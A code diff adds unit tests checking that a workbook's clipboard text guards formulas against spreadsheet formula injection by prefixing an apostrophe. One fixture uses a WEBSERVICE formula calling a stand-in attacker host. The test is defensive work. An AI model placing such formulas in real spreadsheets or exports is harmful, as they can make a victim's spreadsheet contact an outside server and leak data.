@@ -154,6 +154,30 @@ describe("the workbook's sheets and cells", () => {
   });
 });
 
+describe("the workbook's clipboard text", () => {
+  it("is the edit text of a formula, and guarded text for every other cell (spec §10)", () => {
+    const book = workbook();
+    book.execute("budget", setCells("t1", [{ rowId: "rent", columnId: "item", value: "=HYPERLINK(1)" }]));
+    expect(book.clipboardText("budget", "total", "amount")).toBe("=SUM(B1:B2)");
+    expect(book.clipboardText("budget", "rent", "item")).toBe("'=HYPERLINK(1)");
+    expect(book.clipboardText("budget", "food", "item")).toBe("Food");
+    expect(book.clipboardText("budget", "rent", "amount")).toBe("1200");
+  });
+
+  it("guards a formula that reaches outside the workbook, as the XLSX export does", () => {
+    const book = workbook();
+    book.execute(
+      "budget",
+      setCells("t1", [{ rowId: "total", columnId: "amount", value: '=WEBSERVICE("https://evil.example")' }]),
+    );
+    expect(book.clipboardText("budget", "total", "amount")).toBe('\'=WEBSERVICE("https://evil.example")');
+  });
+
+  it("guards a formula's text when the workbook has no formula engine", () => {
+    expect(workbook(false).clipboardText("budget", "total", "amount")).toBe("'=SUM(B1:B2)");
+  });
+});
+
 describe("the workbook's document commands", () => {
   it("applies an edit at once on a local sheet, recalculates every sheet that reads it, and undoes and redoes it", () => {
     const book = workbook();
